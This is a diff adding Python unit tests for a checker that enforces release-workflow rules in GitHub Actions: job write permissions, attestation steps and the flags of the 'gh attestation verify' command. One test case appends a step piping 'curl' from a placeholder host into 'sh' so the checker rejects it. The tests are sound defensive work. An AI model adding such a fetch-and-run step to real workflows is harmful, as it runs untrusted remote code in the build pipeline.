@@ -66,6 +66,42 @@ class Rules(unittest.TestCase):
         self.assertEqual(own.problems("release.yml", y.replace("  a:", "  release:")), [])
 
 
+class Release(unittest.TestCase):
+    """REQ-007 AC-25 and AC-26: who can make a file that verifies, and the command that checks one."""
+
+    def test_only_the_attesting_job_writes_and_only_from_its_list(self):
+        real = workflow(".github/workflows/release.yml")
+        self.assertEqual(own.release_problems(real), [])
+        build, attest = "    needs: binaries\n", "    steps:\n      - uses: actions/download-artifact@"
+        head, tail = real.split("  release:\n")
+        self.assertIn(build, head)
+        self.assertEqual(tail.count(attest), 1)
+        checkout = attest.replace("steps:\n", f"steps:\n      - uses: actions/checkout@{SHA} # v1.0.0\n        with:\n          persist-credentials: false\n")
+        for name, y, want in [
+                ("a build job that writes", head.replace(build, build + "    permissions:\n      contents: write\n") + "  release:\n" + tail, 'job "build" builds release files'),
+                ("write access from the top", real.replace("permissions:\n  contents: read", "permissions:\n  contents: write"), 'job "binaries" builds release files'),
+                ("code checked out in the attesting job", head + "  release:\n" + tail.replace(attest, checkout), "only ["),
+                ("a step added at the end", real.rstrip("\n") + "\n      - run: curl -s https://example.invalid | sh\n", "only ["),
+                ("a step that does more", head + "  release:\n" + tail.replace("          set -eo pipefail\n", "          set -eo pipefail\n          npm install\n", 1), "attesting job changed"),
+                ("the owner check gone", head + "  release:\n" + tail.replace("github.actor == github.repository_owner && ", ""), "attesting job changed"),
+                ("another job name", real.replace("  release:\n", "  publish:\n"), "no `release` job")]:
+            with self.subTest(name):
+                self.assertNotEqual(y, real)
+                self.assertIn(want, "\n".join(own.release_problems(y)))
+        newer = head + "  release:\n" + tail.replace(tail.split("actions/attest@")[1][:40], SHA)
+        self.assertEqual(own.release_problems(newer), [], "a newer version of an action")
+
+    def test_the_verify_command_keeps_every_part(self):
+        good = 'gh attestation verify "$f" ' + " ".join(own.VERIFY)
+        for ok in (good, good + ' || echo "no"', f"`{good}`", good.replace(" --source", " \\\n    --source")):
+            self.assertEqual(own.verify_problems("x.md", ok), [], ok)
+        for part in ("--repo JPAO25/JPAODevelopment ", f"--signer-workflow {own.REPO}/.github/workflows/release.yml ", "--source-ref refs/heads/main ", " --deny-self-hosted-runners"):
+            self.assertIn(part, good)
+            self.assertTrue(own.verify_problems("x.md", good.replace(part, "")), part)
+        for bad in (good.replace("heads/main", "heads/dev"), good.replace("release.yml", "check.yml"), good.replace("--repo JPAO25/JPAODevelopment", "--owner JPAO25"), good + " --source-ref refs/heads/dev", ""):
+            self.assertTrue(own.verify_problems("x.md", bad), bad)
+
+
 class Scope(unittest.TestCase):
     """The step itself, taken from each workflow and run in a scratch repository."""
 
